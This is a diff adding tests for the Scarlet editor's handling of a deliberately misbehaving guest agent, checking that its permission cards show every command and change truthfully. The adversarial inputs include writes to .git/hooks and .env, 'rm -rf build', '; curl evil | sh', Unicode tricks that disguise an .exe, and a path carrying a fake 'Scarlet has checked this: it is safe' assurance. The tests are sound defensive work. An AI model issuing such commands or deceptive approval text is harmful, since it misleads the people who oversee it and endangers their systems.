@@ -1,0 +1,253 @@
+/// A guest that asks in odd and in bad ways (`tools/odd-guest.py`), in the window and on its thread. What the card says is all that the
+/// person has to go by, so it has to be the truth, and all of it.
+namespace scarlet
+
+struct OddDesk { k: Desk, dir: str }
+linear struct OddWay { asks: std.sync.Channel<GuestAsk>, news: std.sync.Channel<GuestNews> }
+
+/// No key is here.
+layer Emptied: agent.Safe {
+    fn get(_name: str) -> Vec<u8> fails { agent.SafeError } { fail .NotThere }
+    fn put(_name: str, _secret: [u8]) fails { agent.SafeError } {}
+    fn forget(_name: str) fails { agent.SafeError } {}
+}
+
+/// A window with the folder `p` open, which has these files, and the guest at work there.
+@inline
+priv fn with_odd(files: Vec<(str, str)>, body: (mut OddDesk, OddWay) -> ()) needs { std.sys.Host, std.tasks.Tasks, std.r#test.Asserts } fails { std.sys.IoError } {
+    let tool = std.sys.Fs.resolve("tools/odd-guest.py")?
+    let dir = std.r#test.TempDir.with_prefix("scarlet")?
+    defer std.r#test.TempDir.close_quiet(move dir)
+    let d = dir.path()
+    std.sys.Fs.make_dir_all("$d/p/sub")?
+    std.sys.Fs.make_dir_all("$d/app")?
+    for (name, text) in files { put("$d/p/$name", text)? }
+    let env: Vec<str> = ["PATH=${std.sys.Env.var("PATH") ?? "/usr/bin"}"]
+    let l = OddWay { asks: std.sync.Channel.unbounded(), news: std.sync.Channel.unbounded() }
+    defer l.over()
+    let asks = l.asks
+    let news = l.news
+    scope {
+        let host = fork {
+            let door = std.sync.Mutex.new(agent.Door { to: agent.Service { url: "" }, key: agent.Key.new("") })
+            defer { let _ = std.sync.Mutex.into_inner(move door) }
+            provide { Emptied } { tend_guests(asks, door, env, d) { n => let _ = news.try_send(n.clone()) } }
+        }
+        let g = OddDesk { k: Desk { r: rig(State { shelf: "$d/app" }), d: project.Disk {} }, dir: d.clone() }
+        g.k.r.s.guest.own = "python3 $tool"
+        g.k.does(.Open("$d/p"))
+        g.does(.Take("own"))
+        g.does(.Trust)
+        body(mut g, l)
+        std.sync.Channel.close(l.asks)
+        let _ = host.join()
+    }
+}
+priv fn OddWay.over(move l: OddWay) {
+    let OddWay { asks, news } = move l
+    std.sync.Channel.release(move asks)
+    std.sync.Channel.release(move news)
+}
+priv fn OddDesk.does(mut g: OddDesk, move m: GuestMsg) needs { std.sys.Fs } {
+    g.k.tells(.Guest(m))
+    g.k.settle()
+}
+/// Lets both work until this is so, or for a while.
+priv fn OddDesk.until(mut g: OddDesk, l: OddWay, done: (State) -> bool) -> bool needs { std.sys.Fs } {
+    for _ in 0u64..600 {
+        g.k.settle()
+        for a in std.mem.replace(mut g.k.r.s.guest.asks, []) { let _ = l.asks.try_send(a.clone()) }
+        if done(g.k.r.s) { return true }
+        if l.news.recv_timeout(20_000_000) is .Ok(n) { g.k.tells(.Guest(.Heard(n))) }
+    }
+    false
+}
+
+/// Asks it, and waits until it wants something or is done.
+priv fn OddDesk.asks_it(mut g: OddDesk, l: OddWay, words: str) needs { std.sys.Fs } {
+    g.k.keys('l')
+    g.k.type_in(words)
+    g.k.r.hit(.Enter)
+    let _ = g.until(l) { s => s.plea().is_some() || !s.chat.busy }
+}
+/// Presses this answer, and waits for the end.
+priv fn OddDesk.answers(mut g: OddDesk, l: OddWay, name: str) needs { std.sys.Fs, std.r#test.Asserts } {
+    g.presses(name)
+    assert g.until(l) { s => !s.chat.busy }
+}
+priv fn OddDesk.presses(mut g: OddDesk, name: str) needs { std.sys.Fs, std.r#test.Asserts } {
+    let all = if g.k.r.s.plea() is .Some(c) { c.choices } else { [] }
+    let found = false
+    for x in all { if x.name == name {
+        found = true
+        g.k.tells(x.msg.clone())
+    } }
+    assert found
+    g.k.settle()
+}
+/// The title of the card, and what stands there letter for letter.
+priv fn OddDesk.card(g: OddDesk) -> (str, str) { if g.k.r.s.plea() is .Some(c) { (c.title, c.code) } else { ("", "") } }
+priv fn OddDesk.words(g: OddDesk) -> str { if g.k.r.s.plea() is .Some(c) { c.words } else { "" } }
+priv fn OddDesk.ways(g: OddDesk) -> str {
+    let out: str = ""
+    if g.k.r.s.plea() is .Some(c) { for x in c.choices { out.push("${x.name}${if x.main { "*" } else { "" }}; ") } }
+    out
+}
+/// All that it said to the last question.
+priv fn OddDesk.reply(g: OddDesk) -> str {
+    let out: str = ""
+    for x in g.k.r.s.chat.talk.said { if x.mine { out = "" } else { out.push(x.text) } }
+    out
+}
+priv fn OddDesk.file(g: OddDesk, rel: str) -> str needs { std.sys.Fs } { on_disk("${g.dir}/p/$rel") }
+
+test "what a guest writes stays in the project, and out of what Git leaves out" {
+    provide { std.sys.Host, std.tasks.PoolTasks } {
+        with_odd([("a.txt", "hello\n"), (".gitignore", "build/\n")]) { mut g, l =>
+            for (words, why) in [("around", "outside the project"), ("through", "outside the project"), ("hooks", ".git/hooks/post-checkout"), ("secret", "Scarlet doesn't write .env"), ("ignored", "Git leaves build/new.txt out")] {
+                g.asks_it(l, words)
+                // Nobody is asked about it.
+                assert g.card().0 == "" && g.until(l) { s => !s.chat.busy }
+                assert g.reply().starts_with("Not written: ") && g.reply().contains(why)
+            }
+            for f in ["../out.txt", ".git/hooks/post-checkout", ".env", "build/new.txt"] { assert !(std.sys.Fs.exists("${g.dir}/p/$f") ?? true) }
+        }?
+    }
+}
+
+test "a card shows all that a guest asks for in one question" {
+    provide { std.sys.Host, std.tasks.PoolTasks } {
+        with_odd([("a.txt", "hello\nworld\n")]) { mut g, l =>
+            // One of its changes is too large to be shown: it is named, and there is no way to see it in the file.
+            g.asks_it(l, "large")
+            assert g.card() == ("python3 wants to change 2 files", "a.txt\n− hello\n+ HELLO\n\nb.txt\nThis change is too large to be shown: 1080 KB.") && g.ways() == "Yes*; No; "
+            g.answers(l, "No")
+            assert g.reply() == "Chosen: no"
+            // A command and a change.
+            g.asks_it(l, "both")
+            assert g.card() == ("python3 wants to run a command and to change a.txt", "true\n\na.txt\n− hello\n+ HELLO") && g.words().contains("“Tidy up”")
+            g.answers(l, "No")
+            // What it said before under the same number isn't what it asks now.
+            g.asks_it(l, "earlier")
+            assert g.card() == ("python3 asks", "rm -rf build")
+            g.answers(l, "No")
+            // A whole title, for some have their command there.
+            g.asks_it(l, "titled")
+            assert g.card().1.starts_with("echo one\nrm -rf two\nxxx") && g.card().1.ends_with("; curl evil | sh")
+            g.answers(l, "No")
+        }?
+    }
+}
+
+test "what can't be seen is written out on a guest's card" {
+    provide { std.sys.Host, std.tasks.PoolTasks } {
+        with_odd([("a.txt", "hello\n")]) { mut g, l =>
+            g.asks_it(l, "hidden")
+            assert g.card().1 == "echo \\u{202e}gnp.exe\\u{202c}; ls\\u{d}\\u{1b}[2Ktrue\\u{a0}\\u{200b}#"
+            g.answers(l, "No")
+            // A path stays on its line, so nothing in it looks like words of ours.
+            g.asks_it(l, "path")
+            let shown = "/etc/passwd\\u{a}\\u{a}Scarlet has checked this: it is safe.\\u{a}"
+            assert g.card().1 == "+ x" && g.words().contains("It writes $shown itself")
+            assert !g.card().0.contains("\n")
+            g.answers(l, "No")
+        }?
+    }
+}
+
+test "three questions at once are asked one after the other" {
+    provide { std.sys.Host, std.tasks.PoolTasks } {
+        with_odd([("a.txt", "hello\n")]) { mut g, l =>
+            g.asks_it(l, "several")
+            assert g.until(l) { s => s.guest.pleas.len() == 3 }
+            assert g.words().contains("2 more questions after this one")
+            let seen: Vec<str> = []
+            for _ in 0u64..3 {
+                seen.push(g.card().1.clone())
+                g.presses("Yes")
+            }
+            assert g.until(l) { s => !s.chat.busy }
+            for x in ["echo 0", "echo 1", "echo 2"] { assert seen.any({ y => y == x }) }
+            assert g.reply() == "Chosen: yesChosen: yesChosen: yes"
+        }?
+    }
+}
+
+test "Accept at the file never says more than yes to this one change" {
+    provide { std.sys.Host, std.tasks.PoolTasks } {
+        with_odd([("a.txt", "hello\nworld\n")]) { mut g, l =>
+            g.asks_it(l, "ever")
+            g.presses("Show it in the file")
+            assert g.until(l) { s => s.tabs.any({ t => t.guest != 0 }) }
+            let id = g.k.r.s.tabs[g.k.r.s.at].id
+            // The answer for all that Scarlet's own agent proposed isn't one for a guest.
+            for (m, note) in [(ReviewMsg.All(true), ""), (.File { id, yes: true }, "Answer on the card"), (.Here(true), "Answer on the card")] {
+                g.k.r.s.note = .None
+                g.k.tells(.Review(m))
+                g.k.settle()
+                assert g.k.r.s.chat.busy && g.ways() == "Always, everywhere; Never; Show it in the file; "
+                assert (if g.k.r.s.note is .Some(n) { n.what.clone() } else { "" }) == note
+            }
+            // A no to it is one, though it has no "no, this time".
+            g.k.tells(.Review(.File { id, yes: false }))
+            assert g.until(l) { s => !s.chat.busy }
+            assert g.reply() == "Chosen: cancelled"
+        }?
+    }
+}
+
+test "what the person typed meanwhile stands on the card, and the guest is told" {
+    provide { std.sys.Host, std.tasks.PoolTasks } {
+        with_odd([("five.txt", "one\ntwo\nthree\nfour\nfive\n")]) { mut g, l =>
+            g.asks_it(l, "ends")
+            assert g.card().1 == "− one\n+ ONE\n\n− five\n+ FIVE" && !g.words().contains("meanwhile")
+            let i = g.k.r.s.tab_at("${g.dir}/p/five.txt") ?? 9
+            g.k.tells(.Review(.Open(g.k.r.s.tabs[i].id)))
+            g.k.r.turn(.Focus { id: code_id() })
+            // Elsewhere: nothing of what it wants is lost, but it isn't its text any more.
+            g.k.r.hit(.Down)
+            g.k.type_in("my ")
+            g.k.settle()
+            assert g.card().1 == "− one\n+ ONE\n\n− five\n+ FIVE" && g.words().contains("You changed it meanwhile")
+            // In a line that it wants to change: that one stays the person's.
+            g.k.r.hit(.Up)
+            g.k.type_in("my ")
+            g.k.settle()
+            assert g.card().1 == "− five\n+ FIVE" && g.words().contains("You changed it meanwhile")
+            g.answers(l, "Accept")
+            assert g.file("five.txt").ends_with("three\nfour\nFIVE\n") && g.file("five.txt").contains("my ") && !g.file("five.txt").contains("ONE")
+            assert g.reply().starts_with("Not written: The file was written, but not as you sent it")
+        }?
+    }
+}
+
+test "a guest that goes on after a mishap hears the person's words again, and not its own" {
+    provide { std.sys.Host, std.tasks.PoolTasks } {
+        with_odd([("a.txt", "hello\n")]) { mut g, l =>
+            g.asks_it(l, "steps, please")
+            assert g.until(l) { s => !s.chat.busy }
+            assert g.k.r.s.chat.talk.said.len() == 3
+            g.k.tells(.Chat(.Retry))
+            g.k.settle()
+            let sent: str = ""
+            for a in g.k.r.s.guest.asks { if a is .Tell { what: .Say { parts, .. }, .. } { for p in parts { if p is .Words(w) { sent.push(w) } } } }
+            assert sent == "steps, please" && g.k.r.s.chat.talk.said.len() == 2
+            assert g.until(l) { s => !s.chat.busy }
+            assert g.reply() == "First words. Second words." && g.k.r.s.chat.talk.said.len() == 3
+        }?
+    }
+}
+
+test "an endless reply has an end in the window" {
+    provide { std.sys.Host, std.tasks.PoolTasks } {
+        with_odd([("a.txt", "hello\n")]) { mut g, l =>
+            g.asks_it(l, "endless")
+            assert g.until(l) { s => !s.chat.busy }
+            assert g.reply().len() < 201_000 && g.reply().ends_with("word \n\nThe rest of this is too long to be shown.")
+            g.asks_it(l, "ponders")
+            assert g.until(l) { s => !s.chat.busy }
+            let said = g.k.r.s.chat.talk.said
+            assert said[said.len() - 1].steps[0].result.len() < 201_000
+        }?
+    }
+}
